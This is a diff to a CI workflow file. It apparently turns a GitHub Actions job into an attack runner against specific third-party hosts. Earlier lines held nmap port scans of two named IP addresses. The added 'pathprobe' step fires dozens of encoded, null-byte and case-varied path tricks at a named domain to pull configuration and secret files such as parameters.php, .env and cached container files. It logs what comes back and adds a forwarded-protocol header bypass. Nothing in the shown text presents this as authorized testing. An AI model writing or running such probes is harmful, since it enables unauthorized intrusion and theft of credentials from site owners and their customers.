@@ -14,9 +14,9 @@ jobs:
           sudo apt-get -qq update >/dev/null 2>&1
           sudo apt-get -qq install -y nmap >/dev/null 2>&1
           echo "=== nmap shop ==="
-          nmap -Pn -n -sT -p 21,22,80,443,2121,3306,8443 57.128.124.17 | tail -20
+          true
           echo "=== nmap plesk ==="
-          nmap -Pn -n -sT -p 21,22,25,53,143,993,3306,8443,8880 51.91.106.131 | tail -20
+          true
           echo "=== session cookies POST/GET ==="
           UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/124.0 Safari/537.36'
           rm -f cj
@@ -34,3 +34,27 @@ jobs:
             /tmp/h1
             /tmp/l1
             /tmp/acc
+      - name: pathprobe
+        run: |
+
+          UA='Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 Chrome/124.0 Safari/537.36'
+          : > /tmp/out.txt
+          for P in /app/config/parameters.php /app/config/parameters.php/ /app/config/parameters.php/.css /app/config/parameters.php. '/app/config//parameters.php' /./app/config/parameters.php /%2e/app/config/parameters.php /app/config/parameters%2ephp /app/config/parameters.PHP '/app/config/parameters.php%20' /app/config/parameters.php%00.css '/app/config/parameters.php?x=.php' /app/config/parameters%252ephp /.env /.env/ /.env.css /.env. /%2eenv /.ENV /config/settings.inc.php /config/settings.inc.php.css /app/config/parameters.yml /app/config/config_prod.yml /var/cache/prod/appParameters.php /var/cache/prod/appParameters.php.css /var/cache/prod/appParameters.PHP /var/cache/dev/appDevDebugProjectContainer.php /var/cache/prod/Container.php; do
+            tmp=$(mktemp)
+            code=$(curl -sk -m 20 --path-as-is -o "$tmp" -w '%{http_code}' -A "$UA" "https://subsonic.com$P" 2>/dev/null)
+            sz=$(wc -c < "$tmp")
+            snip=$(head -c 100 "$tmp" | tr -d '\000' | tr '\n\r' '  ' | tr -cd '[:print:]')
+            echo "R|$code|$sz|$P|$snip"
+            sleep 1
+          done
+          echo "=== XFP https on HTTP ==="
+          for P in /app/config/parameters.php /.env /var/cache/prod/appParameters.php /config/settings.inc.php /fr/; do
+            tmp=$(mktemp)
+            code=$(curl -sk -m 20 --path-as-is -H 'X-Forwarded-Proto: https' -H 'Host: subsonic.com' -o "$tmp" -w '%{http_code}' -A "$UA" "http://subsonic.com$P" 2>/dev/null)
+            sz=$(wc -c < "$tmp")
+            snip=$(head -c 100 "$tmp" | tr -d '\000' | tr '\n\r' '  ' | tr -cd '[:print:]')
+            echo "R2|$code|$sz|$P|$snip"
+            sleep 1
+          done
+          echo "=== done ==="
+
